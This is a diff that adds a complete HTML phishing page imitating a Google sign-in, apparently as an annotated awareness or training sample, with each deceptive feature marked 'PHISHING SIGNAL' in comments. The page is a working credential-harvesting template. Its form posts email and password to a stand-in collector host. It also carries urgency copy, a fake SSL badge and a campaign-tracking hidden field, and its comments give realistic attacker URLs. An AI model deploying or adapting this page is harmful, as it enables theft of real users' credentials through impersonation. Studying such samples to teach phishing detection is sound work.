@@ -1,0 +1,243 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <!-- PHISHING SIGNAL: Title mimics Google but domain would differ -->
+  <title>Google - Sign in to continue</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+
+    body {
+      font-family: 'Roboto', Arial, sans-serif;
+      background: #f1f3f4;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      min-height: 100vh;
+      padding: 20px;
+    }
+
+    /* PHISHING SIGNAL: Lookalike logo using CSS text, not real SVG asset */
+    .logo {
+      margin-top: 40px;
+      margin-bottom: 10px;
+      font-size: 36px;
+      font-weight: 700;
+      letter-spacing: -1px;
+    }
+    .logo span:nth-child(1) { color: #4285f4; }
+    .logo span:nth-child(2) { color: #ea4335; }
+    .logo span:nth-child(3) { color: #fbbc05; }
+    .logo span:nth-child(4) { color: #4285f4; }
+    .logo span:nth-child(5) { color: #34a853; }
+    .logo span:nth-child(6) { color: #ea4335; }
+
+    .card {
+      background: #fff;
+      border-radius: 8px;
+      padding: 40px 48px 36px;
+      width: 100%;
+      max-width: 440px;
+      box-shadow: 0 2px 10px rgba(0,0,0,0.12);
+      margin-top: 16px;
+    }
+
+    .card h1 {
+      font-size: 24px;
+      font-weight: 400;
+      color: #202124;
+      margin-bottom: 8px;
+    }
+
+    .card .subtitle {
+      font-size: 16px;
+      color: #202124;
+      margin-bottom: 24px;
+    }
+
+    /* PHISHING SIGNAL: Urgency message to pressure user */
+    .urgency-banner {
+      background: #fce8e6;
+      border: 1px solid #ea4335;
+      border-radius: 4px;
+      padding: 10px 14px;
+      font-size: 13px;
+      color: #c5221f;
+      margin-bottom: 20px;
+      display: flex;
+      align-items: center;
+      gap: 8px;
+    }
+
+    .input-group {
+      position: relative;
+      margin-bottom: 22px;
+    }
+
+    .input-group input {
+      width: 100%;
+      padding: 13px 14px;
+      border: 1px solid #dadce0;
+      border-radius: 4px;
+      font-size: 16px;
+      color: #202124;
+      outline: none;
+      transition: border-color 0.2s;
+    }
+
+    .input-group input:focus {
+      border-color: #1a73e8;
+      box-shadow: 0 0 0 1px #1a73e8;
+    }
+
+    .input-group label {
+      position: absolute;
+      top: -10px;
+      left: 10px;
+      background: white;
+      padding: 0 4px;
+      font-size: 12px;
+      color: #1a73e8;
+    }
+
+    .forgot-link {
+      display: block;
+      color: #1a73e8;
+      font-size: 14px;
+      text-decoration: none;
+      margin-top: -14px;
+      margin-bottom: 28px;
+    }
+    .forgot-link:hover { text-decoration: underline; }
+
+    .btn-signin {
+      background: #1a73e8;
+      color: white;
+      border: none;
+      border-radius: 4px;
+      padding: 10px 24px;
+      font-size: 14px;
+      font-weight: 500;
+      cursor: pointer;
+      float: right;
+      transition: background 0.2s;
+    }
+    .btn-signin:hover { background: #1765cc; }
+
+    .btn-create {
+      background: none;
+      color: #1a73e8;
+      border: none;
+      font-size: 14px;
+      font-weight: 500;
+      cursor: pointer;
+      padding: 10px 0;
+      transition: color 0.2s;
+    }
+    .btn-create:hover { color: #1765cc; }
+
+    .actions {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-top: 8px;
+    }
+
+    /* PHISHING SIGNAL: Fake SSL/security badge */
+    .security-badge {
+      display: flex;
+      align-items: center;
+      gap: 6px;
+      font-size: 11px;
+      color: #5f6368;
+      margin-top: 28px;
+      padding-top: 16px;
+      border-top: 1px solid #e0e0e0;
+    }
+
+    .security-badge::before {
+      content: "🔒";
+      font-size: 13px;
+    }
+
+    footer {
+      margin-top: 20px;
+      font-size: 12px;
+      color: #70757a;
+      display: flex;
+      gap: 20px;
+      flex-wrap: wrap;
+      justify-content: center;
+    }
+
+    footer a {
+      color: #70757a;
+      text-decoration: none;
+    }
+    footer a:hover { text-decoration: underline; }
+
+    /* PHISHING SIGNAL: form action points to a different (attacker) domain */
+    /* In real phishing: <form action="https://evil-collector.ru/grab.php"> */
+  </style>
+</head>
+<body>
+
+  <!-- PHISHING SIGNAL: Typosquatted logo text "G00gle" rendered as "Google" visually -->
+  <div class="logo">
+    <span>G</span><span>o</span><span>o</span><span>g</span><span>l</span><span>e</span>
+  </div>
+
+  <div class="card">
+    <h1>Sign in</h1>
+    <p class="subtitle">Use your G00gle Account</p>
+
+    <!-- PHISHING SIGNAL: Urgency/scare copy -->
+    <div class="urgency-banner">
+      ⚠️ Suspicious activity detected. Verify your identity to secure your account.
+    </div>
+
+    <!--
+      PHISHING SIGNAL: form action points to a harvester endpoint on a different domain
+      Real phishing example: action="https://accounts-g00gle.com.login-verify.net/collect"
+    -->
+    <form action="https://phishing-collector.example.invalid/grab" method="POST">
+
+      <div class="input-group">
+        <label for="email">Email or phone</label>
+        <input type="text" id="email" name="email" autocomplete="off" placeholder="" />
+      </div>
+
+      <!-- PHISHING SIGNAL: Password collected on same page (real Google uses a 2nd page) -->
+      <div class="input-group">
+        <label for="password">Password</label>
+        <input type="password" id="password" name="password" autocomplete="off" />
+      </div>
+
+      <a href="#" class="forgot-link">Forgot password?</a>
+
+      <div class="actions">
+        <button type="button" class="btn-create">Create account</button>
+        <button type="submit" class="btn-signin">Next</button>
+      </div>
+
+      <!-- PHISHING SIGNAL: Hidden field to track victim source -->
+      <input type="hidden" name="campaign_id" value="goog_spoof_2024_v3" />
+    </form>
+
+    <!-- PHISHING SIGNAL: Fake security badge to build false trust -->
+    <div class="security-badge">
+      Secured by Google Account Protection · 256-bit SSL
+    </div>
+  </div>
+
+  <!-- PHISHING SIGNAL: Footer links are dead/fake -->
+  <footer>
+    <a href="#">Help</a>
+    <a href="#">Privacy</a>
+    <a href="#">Terms</a>
+    <span>English (US)</span>
+  </footer>
+
+</body>
+</html>
